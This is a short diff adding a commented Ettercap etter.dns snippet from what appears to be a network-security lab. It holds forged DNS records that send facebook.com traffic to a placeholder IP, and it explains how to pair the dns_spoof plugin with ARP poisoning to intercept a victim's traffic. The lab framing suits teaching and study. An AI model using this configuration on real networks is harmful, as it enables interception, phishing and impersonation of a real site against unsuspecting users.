@@ -1,0 +1,18 @@
+# General format of the forged entries added to Ettercap's etter.dns file
+# (/etc/ettercap/etter.dns) to redirect facebook.com traffic during the
+# DNS-spoofing portion of this lab. IP shown is a placeholder — the actual
+# lab used an address controlled for the exercise, not a real destination.
+#
+#   <domain>            A    <spoofed-ip>
+#   *.<domain>          A    <spoofed-ip>
+#   www.<domain>        A    <spoofed-ip>
+#
+# Example as used against facebook.com:
+facebook.com            A    203.0.113.10
+*.facebook.com          A    203.0.113.10
+www.facebook.com        A    203.0.113.10
+#
+# After saving, dns_spoof is activated from Ettercap's Plugins menu while
+# ARP poisoning is active, so the two attacks work together: ARP poisoning
+# gets the victim's traffic routed through this host, and dns_spoof rewrites
+# the DNS answers as they pass through.
